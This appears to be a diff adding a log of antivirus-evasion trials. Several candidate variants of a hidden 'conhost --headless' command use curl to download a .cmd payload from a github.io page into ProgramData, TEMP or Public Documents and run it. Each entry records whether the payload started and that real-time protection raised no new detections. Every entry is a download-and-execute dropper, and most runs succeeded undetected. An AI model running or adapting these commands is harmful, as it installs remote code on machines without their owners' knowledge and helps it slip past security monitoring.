@@ -1,0 +1,72 @@
+=== cand=e1 rep=1 2026-12-24T19:14:39.3943993+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%ProgramData%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%ProgramData%\photon.cmd""
+RESULT: created pid=8204 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e1 rep=2 2026-12-24T19:14:36.8257391+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%ProgramData%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%ProgramData%\photon.cmd""
+RESULT: created pid=7132 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e1 rep=3 2026-12-24T19:14:34.8409155+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%ProgramData%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%ProgramData%\photon.cmd""
+RESULT: created pid=6404 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e2 rep=1 2026-12-24T19:14:34.2314537+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c curl -fsSL --retry 2 -o %ProgramData%\photon.cmd https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221 && %ProgramData%\photon.cmd
+RESULT: created pid=1416 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e2 rep=2 2026-12-24T19:14:34.2210852+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c curl -fsSL --retry 2 -o %ProgramData%\photon.cmd https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221 && %ProgramData%\photon.cmd
+RESULT: created pid=9768 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e2 rep=3 2026-12-24T19:14:53.3240112+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c curl -fsSL --retry 2 -o %ProgramData%\photon.cmd https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221 && %ProgramData%\photon.cmd
+RESULT: created pid=8464 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e3 rep=1 2026-12-24T19:14:36.9960280+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%TEMP%\photon.cmd""
+RESULT: created pid=6264 wait=0
+payload started=False after=42s
+installed missing
+new detections: none
+=== cand=e3 rep=2 2026-12-24T19:14:31.3417748+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%TEMP%\photon.cmd""
+RESULT: created pid=6676 wait=0
+payload started=False after=42s
+installed missing
+new detections: none
+=== cand=e3 rep=3 2026-12-24T19:14:31.8182933+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%TEMP%\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%TEMP%\photon.cmd""
+RESULT: created pid=9880 wait=0
+payload started=False after=42s
+installed missing
+new detections: none
+=== cand=e5 rep=1 2026-12-24T19:14:35.2397753+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%PUBLIC%\Documents\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%PUBLIC%\Documents\photon.cmd""
+RESULT: created pid=1340 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e5 rep=2 2026-12-24T19:14:33.2092684+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%PUBLIC%\Documents\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%PUBLIC%\Documents\photon.cmd""
+RESULT: created pid=8688 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
+=== cand=e5 rep=3 2026-12-24T19:14:36.3148275+00:00 RTP=True BM=True sig=1.467.152.0 ===
+RUN: conhost --headless cmd /c "curl -fsSL --retry 2 -o "%PUBLIC%\Documents\photon.cmd" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/s.txt?v=221" && "%PUBLIC%\Documents\photon.cmd""
+RESULT: created pid=932 wait=0
+payload started=True after=2s
+installed size=12777472
+new detections: none
